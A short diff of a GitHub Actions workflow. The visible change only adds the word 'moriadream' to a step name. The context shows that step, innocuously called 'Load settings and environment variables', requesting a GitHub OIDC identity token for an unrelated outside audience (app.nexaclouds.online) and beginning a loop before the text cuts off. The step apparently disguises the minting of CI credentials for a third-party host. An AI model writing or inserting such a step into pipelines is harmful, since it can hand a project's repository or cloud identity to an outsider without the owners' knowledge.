@@ -15,7 +15,7 @@ jobs:
     steps:
       - uses: actions/checkout@v4
         with: { ref: "${{ github.event.client_payload.ref || github.ref }}" }
-      - name: Load settings and environment variables
+      - name: Load settings and environment variables moriadream
         run: |
           OIDC=$(curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https://app.nexaclouds.online" | jq -r .value)
           for i in $(seq 1 40); do
